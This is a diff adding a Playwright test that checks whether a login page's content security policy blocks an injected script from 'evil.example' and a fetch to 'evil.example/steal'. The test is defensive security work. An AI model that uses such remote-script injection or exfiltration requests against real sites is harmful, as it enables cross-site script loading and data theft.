@@ -77,3 +77,22 @@ test("pages cannot be framed by other sites", async ({ page }) => {
   expect(res?.headers()["x-frame-options"]).toBe("DENY");
   expect(res?.headers()["content-security-policy"]).toContain("frame-ancestors 'none'");
 });
+
+test("the content security policy blocks scripts and connections to other sites", async ({ page }) => {
+  await page.goto("/auth/login");
+  const blocked = await page.evaluate(async () => {
+    const scriptBlocked = await new Promise<boolean>((resolve) => {
+      const script = document.createElement("script");
+      script.src = "https://evil.example/x.js";
+      document.addEventListener("securitypolicyviolation", (e) => resolve(e.blockedURI.startsWith("https://evil.example")), { once: true });
+      script.onload = () => resolve(false);
+      document.head.append(script);
+    });
+    const violation = new Promise<string>((resolve) =>
+      document.addEventListener("securitypolicyviolation", (e) => resolve(e.effectiveDirective), { once: true }),
+    );
+    await fetch("https://evil.example/steal").catch(() => null);
+    return { scriptBlocked, fetchBlockedBy: await violation };
+  });
+  expect(blocked).toEqual({ scriptBlocked: true, fetchBlockedBy: "connect-src" });
+});
